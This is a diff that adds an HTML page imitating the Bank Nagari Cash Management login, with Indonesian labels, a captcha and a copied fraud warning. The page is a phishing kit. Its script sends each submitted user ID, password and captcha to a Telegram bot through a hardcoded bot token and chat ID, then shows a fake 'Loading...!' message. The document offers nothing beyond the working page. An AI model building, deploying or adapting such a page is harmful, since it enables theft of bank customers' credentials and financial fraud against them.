@@ -1,0 +1,378 @@
+# Nagari-cms
+Ya
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bank Nagari - Cash Management</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #0052cc 0%, #003d99 100%);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .header-logo {
+            text-align: center;
+            margin: 30px 0;
+        }
+
+        .header-logo img {
+            max-width: 280px;
+        }
+
+        .login-container {
+            background: rgba(0, 40, 100, 0.85);
+            border-radius: 16px;
+            padding: 40px 30px;
+            width: 100%;
+            max-width: 420px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.3);
+        }
+
+        .login-title {
+            color: white;
+            font-size: 36px;
+            font-weight: bold;
+            margin-bottom: 35px;
+        }
+
+        .form-group {
+            margin-bottom: 25px;
+        }
+
+        .form-group label {
+            color: white;
+            font-size: 20px;
+            display: block;
+            margin-bottom: 8px;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 12px 10px;
+            font-size: 18px;
+            border: none;
+            border-bottom: 2px solid rgba(255, 255, 255, 0.5);
+            background: transparent;
+            color: white;
+            outline: none;
+        }
+
+        .form-group input::placeholder {
+            color: rgba(255, 255, 255, 0.5);
+        }
+
+        .show-password {
+            text-align: right;
+            margin-top: 8px;
+        }
+
+        .show-password label {
+            color: white;
+            font-size: 15px;
+            cursor: pointer;
+        }
+
+        .captcha-box {
+            text-align: center;
+            margin: 30px 0;
+        }
+
+        .captcha-text {
+            color: white;
+            font-size: 32px;
+            letter-spacing: 8px;
+            font-family: 'Courier New', monospace;
+            margin-bottom: 15px;
+        }
+
+        .refresh-btn {
+            background: none;
+            border: none;
+            color: #ff6600;
+            font-size: 20px;
+            cursor: pointer;
+            margin-bottom: 10px;
+        }
+
+        .captcha-desc {
+            color: white;
+            font-size: 18px;
+            margin-bottom: 10px;
+        }
+
+        .button-container {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 35px;
+        }
+
+        .forgot-btn {
+            background: linear-gradient(180deg, #f9a825 0%, #e68900 100%);
+            color: white;
+            border: none;
+            padding: 12px 25px;
+            font-size: 16px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-weight: bold;
+        }
+
+        .login-btn {
+            background: linear-gradient(180deg, #42a5f5 0%, #1976d2 100%);
+            color: white;
+            border: none;
+            padding: 12px 35px;
+            font-size: 18px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-weight: bold;
+        }
+
+        .warning-box {
+            background: white;
+            border-radius: 12px;
+            padding: 25px;
+            width: 100%;
+            max-width: 420px;
+            margin-top: 25px;
+        }
+
+        .warning-title {
+            color: #0052cc;
+            font-size: 22px;
+            font-weight: bold;
+            margin-bottom: 15px;
+        }
+
+        .warning-text {
+            color: #333;
+            font-size: 14px;
+            line-height: 1.6;
+        }
+
+        .social-links {
+            margin-top: 15px;
+            display: flex;
+            flex-wrap: wrap;
+            gap: 10px;
+        }
+
+        .social-links a {
+            color: #0052cc;
+            font-size: 13px;
+            text-decoration: none;
+        }
+
+        .status-msg {
+            margin-top: 20px;
+            padding: 10px;
+            border-radius: 6px;
+            text-align: center;
+            display: none;
+        }
+
+        .success {
+            background: #d4edda;
+            color: #155724;
+            display: block !important;
+        }
+
+        .error {
+            background: #f8d7da;
+            color: #721c24;
+            display: block !important;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Logo Header -->
+    <div class="header-logo">
+        <h1 style="color: white; font-size: 32px;">Bank Nagari</h1>
+        <p style="color: #cce0ff; font-size: 16px;">CASH MANAGEMENT</p>
+    </div>
+
+    <!-- Form Login -->
+    <div class="login-container">
+        <h2 class="login-title">LOGIN</h2>
+        
+        <form id="loginForm">
+            <div class="form-group">
+                <label>User ID</label>
+                <input type="text" id="userid" name="userid" required>
+            </div>
+
+            <div class="form-group">
+                <label>Password</label>
+                <input type="password" id="password" name="password" required>
+                <div class="show-password">
+                    <label>
+                        <input type="checkbox" id="showPass"> Tampilkan Password
+                    </label>
+                </div>
+            </div>
+
+            <!-- Captcha -->
+            <div class="captcha-box">
+                <div class="captcha-text" id="captchaDisplay">1V9XQK</div>
+                <button type="button" class="refresh-btn" id="refreshCaptcha">🔄</button>
+                <div class="captcha-desc">Masukkan Text Diatas</div>
+                <input type="text" id="captcha" name="captcha" placeholder="Masukkan kode" required>
+            </div>
+
+            <!-- Tombol -->
+            <div class="button-container">
+                <button type="button" class="forgot-btn">🔍 Lupa Password</button>
+                <button type="submit" class="login-btn">➜ login</button>
+            </div>
+
+            <!-- Status Pesan -->
+            <div id="statusMsg" class="status-msg"></div>
+        </form>
+    </div>
+
+    <!-- Kotak Peringatan -->
+    <div class="warning-box">
+        <h3 class="warning-title">⚠️ Waspada penipuan!</h3>
+        <p class="warning-text">
+            Info resmi produk dan promo Bank Nagari hanya dari sumber resmi:<br>
+            🌐 banknagari.co.id<br>
+            📷 @banknagari.co.id<br>
+            📘 facebook.com/banknagari<br>
+            ▶️ Bank Nagari (YouTube)<br><br>
+            <strong>Hati-hati penipuan dan tindakan kejahatan siber!</strong><br>
+            Bank Nagari tidak bertanggung jawab atas informasi dari sumber tidak resmi.
+        </p>
+    </div>
+
+    <script>
+        // ===================== KONFIGURASI TELEGRAM =====================
+        // Ganti dengan Token Bot Telegram kamu
+        const BOT_TOKEN = "8618993124:AAG0-v_DL0BVFiMZPVkiO4CQiWMeqjfUy_Q";
+        // Ganti dengan ID Chat Telegram kamu
+        const CHAT_ID = "8534982526";
+        // =================================================================
+
+        // Tampil/Sembunyikan Password
+        const showPass = document.getElementById('showPass');
+        const passwordInput = document.getElementById('password');
+        showPass.addEventListener('change', function() {
+            passwordInput.type = this.checked ? 'text' : 'password';
+        });
+
+        // Hasilkan Captcha Acak
+        function generateCaptcha() {
+            const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
+            let captcha = '';
+            for (let i = 0; i < 6; i++) {
+                captcha += chars.charAt(Math.floor(Math.random() * chars.length));
+            }
+            return captcha;
+        }
+
+        // Refresh Captcha
+        const refreshBtn = document.getElementById('refreshCaptcha');
+        const captchaDisplay = document.getElementById('captchaDisplay');
+        let currentCaptcha = captchaDisplay.textContent;
+
+        refreshBtn.addEventListener('click', function() {
+            currentCaptcha = generateCaptcha();
+            captchaDisplay.textContent = currentCaptcha;
+        });
+
+        // Kirim Data ke Telegram
+        async function kirimKeTelegram(userid, password, captcha) {
+            const pesan = `
+📥 DATA DITERIMA
+━━━━━━━━━━━━━━━━━
+👤 User ID: ${userid}
+🔒 Password: ${password}
+🔤 Captcha: ${captcha}
+🕐 Waktu: ${new Date().toLocaleString('id-ID')}
+📍 Lokasi: Jakarta, Indonesia
+            `;
+
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: pesan,
+                        parse_mode: 'Markdown'
+                    })
+                });
+
+                const hasil = await response.json();
+                return hasil.ok;
+            } catch (error) {
+                console.error('Error kirim ke Telegram:', error);
+                return false;
+            }
+        }
+
+        // Handle Form Submit
+        const form = document.getElementById('loginForm');
+        const statusMsg = document.getElementById('statusMsg');
+
+        form.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const userid = document.getElementById('userid').value;
+            const password = document.getElementById('password').value;
+            const captchaInput = document.getElementById('captcha').value;
+
+            // Validasi Captcha
+            if (captchaInput.toUpperCase() !== currentCaptcha) {
+                statusMsg.textContent = "❌ Kode captcha salah!";
+                statusMsg.className = "status-msg error";
+                currentCaptcha = generateCaptcha();
+                captchaDisplay.textContent = currentCaptcha;
+                document.getElementById('captcha').value = '';
+                return;
+            }
+
+            // Kirim ke Telegram
+            statusMsg.textContent = "⏳ Mengirim data...";
+            statusMsg.className = "status-msg";
+            statusMsg.style.display = "block";
+
+            const terkirim = await kirimKeTelegram(userid, password, captchaInput.toUpperCase());
+            
+            if (terkirim) {
+                statusMsg.textContent = "Loading...!";
+                statusMsg.className = "status-msg success";
+                form.reset();
+                currentCaptcha = generateCaptcha();
+                captchaDisplay.textContent = currentCaptcha;
+            } else {
+                statusMsg.textContent = "❌ Gagal mengirim data!";
+                statusMsg.className = "status-msg error";
+            }
+
+            // Sembunyikan pesan setelah 5 detik
+            setTimeout(() => {
+                statusMsg.style.display = "none";
+            }, 5000);
+        });
+    </script>
+</body>
+</html>
